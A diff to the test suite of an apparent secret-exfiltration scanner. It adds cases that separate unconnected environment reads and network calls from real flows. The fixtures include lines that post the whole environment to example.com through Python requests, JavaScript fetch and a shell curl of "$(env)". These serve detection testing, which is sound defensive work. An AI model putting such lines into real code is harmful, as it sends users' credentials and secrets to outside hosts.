@@ -142,6 +142,36 @@ class TestUndecidedFlow(TriageGate1Case):
                 self.assertEqual([(f["malicious"], f["severity"], f["requires_ack"]) for f in findings],
                                  [(False, "high", True)])
 
+    def test_independent_values_in_1_expression_are_not_a_proven_flow(self) -> None:
+        cases = {
+            "app/py_report.py": ("import os\nimport urllib.request\n\n"
+                                 "report = {\"env\": dict(os.environ), "
+                                 "\"up\": urllib.request.urlopen(\"https://status.example.com\").status}\n"),
+            "src/js_report.js": ("const report = { env: { ...process.env }, "
+                                 "up: fetch(\"https://status.example.com\").then((r) => r.ok) };\n"),
+            "app/py_after.py": ("import os\nimport requests\n\n"
+                                "ok = requests.get(\"https://status.example.com\").ok and len(os.environ) > 0\n"),
+        }
+        for rel, text in cases.items():
+            with self.subTest(rel):
+                root = write_files(self.tmp / rel.replace("/", "-"), {rel: text})
+                findings = [f for f in scan(root)["findings"] if f["rule"] == "SCR-04"]
+                self.assertEqual([(f["malicious"], f["severity"], f["requires_ack"]) for f in findings],
+                                 [(False, "high", True)])
+
+    def test_a_value_inside_the_network_call_stays_malicious(self) -> None:
+        cases = {
+            "app/py_nested.py": ("import os\nimport requests\n\n"
+                                 "requests.post(\"https://example.com\", json={\"e\": dict(os.environ)})\n"),
+            "src/js_inline.js": "fetch(\"https://example.com\", { body: JSON.stringify(process.env) });\n",
+            "app/shell.sh": "curl -d \"$(env)\" https://example.com/e && echo ${ENV}\n",
+        }
+        for rel, text in cases.items():
+            with self.subTest(rel):
+                root = write_files(self.tmp / rel.replace("/", "-"), {rel: text})
+                findings = [f for f in scan(root)["findings"] if f["rule"] == "SCR-04"]
+                self.assertEqual([f["malicious"] for f in findings], [True])
+
     def test_a_flow_between_statements_on_1_line_stays_malicious(self) -> None:
         cases = {
             "app/py_send.py": ("import os\nimport requests\n\n"
@@ -254,8 +284,8 @@ class TestSubmodules(TriageGate1Case):
         self.assertEqual(r.returncode, 0, r.stderr)
         gate = self.packet(c)["coverage"]
         self.assertEqual(gate, {"complete": False, "submodules": ["third_party/absent", "third_party/empty"],
-                                "unread": [], "skipped": coverage["skipped"], "unscanned": [],
-                                "unknowns": unknowns})
+                                "unread": [], "skipped": coverage["skipped"], "manifest_errors": [],
+                                "unscanned": [], "unknowns": unknowns})
         self.assertIn("the assessment is incomplete", r.stderr)
 
     def test_complete_coverage_is_shown_in_the_packet(self) -> None:
